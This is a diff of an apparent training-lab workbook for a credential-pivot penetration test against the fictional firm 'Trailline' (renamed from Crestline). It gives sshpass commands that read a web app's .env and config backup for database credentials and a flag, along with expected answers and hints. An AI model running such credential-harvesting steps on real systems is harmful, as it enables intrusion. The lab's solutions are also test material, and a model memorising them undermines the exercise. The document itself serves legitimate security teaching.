@@ -1,4 +1,4 @@
-# Crestline Financial - Credential Pivot Attack
+# Trailline - Credential Pivot Attack
 
 !!! note "Workbook generated from the lab definition"
     This walkthrough was generated from `linux-4-1-credential-pivot-attack/lab.yaml` and reviewed for
@@ -8,7 +8,7 @@
 
 ## Before You Begin
 
-- [ ] Launched **Crestline Financial - Credential Pivot Attack** in the platform
+- [ ] Launched **Trailline - Credential Pivot Attack** in the platform
 - [ ] Opened the lab browser or terminal
 - [ ] You can reach the target shown in the exercise
 - [ ] Estimated time: **50 minutes** · Difficulty: **intermediate**
@@ -21,14 +21,13 @@
 
 ## Scenario
 
-Crestline Financial Services, a regional investment firm based in Charlotte,
-North Carolina, engaged your team at Apex Red Team for an internal network
-penetration test. Phase 1 is complete - your team gained initial access to the
+Trailline, a regional investment firm based in Charlotte,
+North Carolina, engaged your security team for an internal network penetration test. Phase 1 is complete - your team gained initial access to the
 company's front-end web server through a vulnerability in their customer portal.
 
 You now have SSH access to the web server as the "webdev" service account. Your
 objective for Phase 2 is lateral movement: find a way to reach other systems on
-the internal network. Crestline's IT manager, Nathan Cole, mentioned during the
+the internal network. Trailline's IT manager, Nathan Cole, mentioned during the
 scoping call that the web application connects to an internal database server
 that "only the app can reach." He's confident the database credentials are
 properly secured.
@@ -84,7 +83,7 @@ Expected: `webdev`
 **Discover application config with database credentials**
 
 ```bash
-sshpass -p '{cred.webdev.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.webdev.user}@<target> 'cat /var/www/crestline-portal/.env 2>/dev/null | grep DB_PASS' 2>&1
+sshpass -p '{cred.webdev.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.webdev.user}@<target> 'cat /var/www/trailline-portal/.env 2>/dev/null | grep DB_PASS' 2>&1
 ```
 
 Expected: `F1n4nc3_DB_Pr0d#`
@@ -92,7 +91,7 @@ Expected: `F1n4nc3_DB_Pr0d#`
 **Find flag part 1 on web server**
 
 ```bash
-sshpass -p '{cred.webdev.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.webdev.user}@<target> 'cat /var/www/crestline-portal/config/api_keys.bak 2>/dev/null | grep -o "assessment_token=[a-z0-9_]*" | sed "s/^assessment_token=//"' 2>&1
+sshpass -p '{cred.webdev.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.webdev.user}@<target> 'cat /var/www/trailline-portal/config/api_keys.bak 2>/dev/null | grep -o "assessment_token=[a-z0-9_]*" | sed "s/^assessment_token=//"' 2>&1
 ```
 
 Expected: `cr3d`
@@ -135,7 +134,7 @@ and any files ending in .env, .conf, .cfg, or .ini.
 
 <details><summary>Hint 2 (unlocks after 16 minutes)</summary>
 
-Look in /var/www/crestline-portal/. The application has a .env file and a
+Look in /var/www/trailline-portal/. The application has a .env file and a
 config/ directory. One of these contains the database credentials including
 the hostname, username, and password. Use those to SSH to the database server.
 
@@ -143,7 +142,7 @@ the hostname, username, and password. Use those to SSH to the database server.
 
 <details><summary>Hint 3 (unlocks after 24 minutes)</summary>
 
-The file /var/www/crestline-portal/.env contains DB_PASS=F1n4nc3_DB_Pr0d#
+The file /var/www/trailline-portal/.env contains DB_PASS=F1n4nc3_DB_Pr0d#
 and DB_HOST=dbserver. Use these credentials to SSH to the database server
 as dbadmin. Once there, check the dbadmin home directory for the assessment
 marker. The first flag part is on the webserver in the config directory.
